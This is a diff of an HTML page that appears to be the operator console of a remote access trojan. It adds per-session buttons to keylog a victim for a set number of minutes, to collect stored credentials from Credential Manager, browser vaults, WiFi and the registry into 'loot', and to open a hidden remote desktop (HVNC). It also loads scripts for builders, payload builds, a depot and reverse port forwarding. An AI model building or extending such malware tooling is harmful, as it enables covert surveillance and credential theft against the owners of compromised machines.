         <i class="fas fa-terminal" style="color:var(--accent);"></i>
         <span id="term-title">Session</span>
       </div>
-      <button class="modal-close" onclick="window.Terminal.close()">
-        <i class="fas fa-times"></i>
-      </button>
+      <div style="display:flex;align-items:center;gap:8px;">
+        <span class="keylog-ctl" title="Keylog this session for N minutes (default 10), then upload the capture to loot">
+          <i class="fas fa-keyboard" style="color:var(--accent);font-size:12px;"></i>
+          <label class="keylog-ctl-label" for="term-keylog-min">Keylog</label>
+          <input id="term-keylog-min" type="number" min="1" max="1440" value="10"
+                 title="Keylog duration in minutes (default 10)"
+                 class="form-input keylog-ctl-input">
+          <span class="keylog-ctl-unit">min</span>
+          <button class="btn btn-ghost btn-sm" onclick="window.Terminal.startKeylog()">Start</button>
+        </span>
+        <button class="btn btn-ghost btn-sm" title="Collect all credentials (Credential Manager, browser vaults, WiFi, registry) into loot"
+                onclick="window.Terminal.lootCreds()">
+          <i class="fas fa-gem"></i><span class="hide-mobile"> Loot creds</span>
+        </button>
+        <!-- Open the HVNC page preselected on this session -->
+        <button class="btn btn-ghost btn-sm" title="Open Remote Desktop (HVNC) for this session"
+                aria-label="Open HVNC for this session"
+                onclick="window.HvncManager.openForSession(window.Terminal.activeSessionId)">
+          <i class="fas fa-eye-slash"></i><span class="hide-mobile"> HVNC</span>
+        </button>
+        <button class="modal-close" onclick="window.Terminal.close()">
+          <i class="fas fa-times"></i>
+        </button>
+      </div>
     </div>
-    <div id="term-output" class="term-output"></div>
-    <div class="term-input-row">
-      <span class="term-prompt">$</span>
-      <input type="text" id="term-input" class="term-input-field"
-             autocomplete="off" spellcheck="false"
-             placeholder="shell whoami - bare OS commands need the 'shell ' prefix"
-             title="Built-in commands (screenshot, jobs:list, ...) work bare; OS commands need the 'shell ' prefix, e.g. shell whoami">
+    <!-- A8: per-session Modules tab -->
+    <div class="tab-strip" role="tablist" style="margin:0 14px 8px;flex-shrink:0;">
+      <button class="tab-strip-btn active" id="term-tab-shell" role="tab"
+              aria-selected="true" title="Interactive shell"
+              onclick="window.Terminal.showTab('shell')">Terminal</button>
+      <button class="tab-strip-btn" id="term-tab-modules" role="tab"
+              aria-selected="false" title="Dependency and capability inventory reported by the agent"
+              onclick="window.Terminal.showTab('modules')">Modules</button>
+    </div>
+    <div id="term-tab-shell-body" style="display:flex;flex-direction:column;flex:1;min-height:0;">
+      <div id="term-output" class="term-output"></div>
+      <div class="term-input-row">
+        <span class="term-prompt">$</span>
+        <input type="text" id="term-input" class="term-input-field"
+               autocomplete="off" spellcheck="false"
+               placeholder="shell whoami - bare OS commands need the 'shell ' prefix"
+               title="Built-in commands (screenshot, jobs:list, ...) work bare; OS commands need the 'shell ' prefix, e.g. shell whoami">
+        <div id="term-hints"
+             style="display:none;position:absolute;left:0;right:0;bottom:100%;z-index:20;
+                    background:var(--card,#161b22);border:1px solid #30363d;border-radius:6px 6px 0 0;
+                    max-height:180px;overflow-y:auto;margin-bottom:2px;"></div>
+      </div>
+    </div>
+    <!-- A8: Modules tab body - refresh via the button (top right) -->
+    <div id="term-tab-modules-body" class="hidden" style="flex:1;min-height:0;display:flex;flex-direction:column;">
+      <div style="display:flex;justify-content:flex-end;padding:8px 14px 0;flex-shrink:0;">
+        <button class="btn btn-ghost btn-sm" title="Reload module inventory"
+                onclick="window.SessionModules.load(window.Terminal.activeSessionId)">
+          <i class="fas fa-sync-alt"></i> Refresh
+        </button>
+      </div>
+      <div id="sess-modules-body" style="flex:1;min-height:0;overflow-y:auto;"></div>
     </div>
   </div>
 </div>
@@ -2105,6 +2997,7 @@ window.MobileMore = {
 <script src="/panel/js/auditview.js"></script>
 <script src="/panel/js/procview.js"></script>
 <script src="/panel/js/screenshots.js"></script>
+<script src="/panel/js/remote.js"></script>
 <script src="/panel/js/notify.js"></script>
 <script src="/panel/js/theme.js"></script>
 <script src="/panel/js/shortcuts.js"></script>
@@ -2112,13 +3005,20 @@ window.MobileMore = {
 <script src="/panel/js/notes.js"></script>
 <script src="/panel/js/builder/randomize.js"></script>
 <script src="/panel/js/builder.js"></script>
+<script src="/panel/js/builds.js"></script>
 <script src="/panel/js/users.js"></script>
 <script src="/panel/js/loot.js"></script>
 <script src="/panel/js/extensions.js"></script>
 <script src="/panel/js/ioc.js"></script>
+<!-- A8: keyword alerts + per-session modules tab -->
+<script src="/panel/js/alerts.js"></script>
+<script src="/panel/js/session_modules.js"></script>
 <script src="/panel/js/rcm.js"></script>
 <script src="/panel/js/rportfwd.js"></script>
 <script src="/panel/js/taskqueue.js"></script>
+<script src="/panel/js/hvnc.js"></script>
+<!-- feat/panel-gaps: depot browser page -->
+<script src="/panel/js/depot.js"></script>
 <script src="/panel/js/app.js"></script>
 </body>
 </html>
